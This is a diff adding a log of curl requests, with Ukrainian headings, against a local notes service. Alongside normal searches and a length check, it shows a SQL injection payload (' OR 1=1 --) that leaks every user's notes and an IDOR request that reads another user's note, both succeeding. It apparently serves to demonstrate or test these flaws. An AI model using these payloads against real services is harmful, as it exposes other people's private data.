@@ -1,0 +1,25 @@
+### 1. Звичайний пошук alice (має повернути лише її нотатки)
+$ curl -s -w '\nHTTP %{http_code}' -G 'http://localhost:5000/notes/search' -H 'X-User: alice' --data-urlencode 'q=мам'
+[{"id":2,"owner":"alice","text":"Подзвонити мамі"}]
+HTTP 200
+
+### 2. АТАКА SQL-ін'єкція: q=' OR 1=1 --
+$ curl -s -w '\nHTTP %{http_code}' -G 'http://localhost:5000/notes/search' -H 'X-User: alice' --data-urlencode "q=' OR 1=1 --"
+[{"id":1,"owner":"alice","text":"Купити молоко"},{"id":2,"owner":"alice","text":"Подзвонити мамі"},{"id":3,"owner":"bob","text":"Пароль від Wi-Fi: bob12345"},{"id":4,"owner":"bob","text":"PIN картки: 4321"}]
+HTTP 200
+
+### 3. Звичайний запит: alice відкриває свою нотатку №1
+$ curl -s -w '\nHTTP %{http_code}' 'http://localhost:5000/notes/1' -H 'X-User: alice'
+{"id":1,"owner":"alice","text":"Купити молоко"}
+HTTP 200
+
+### 4. АТАКА IDOR: alice відкриває нотатку bob №3
+$ curl -s -w '\nHTTP %{http_code}' 'http://localhost:5000/notes/3' -H 'X-User: alice'
+{"id":3,"owner":"bob","text":"Пароль від Wi-Fi: bob12345"}
+HTTP 200
+
+### 5. Валідація: занадто довгий q (60 символів)
+$ curl -s -w '\nHTTP %{http_code}' -G 'http://localhost:5000/notes/search' -H 'X-User: alice' --data-urlencode 'q=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa'
+[]
+HTTP 200
+
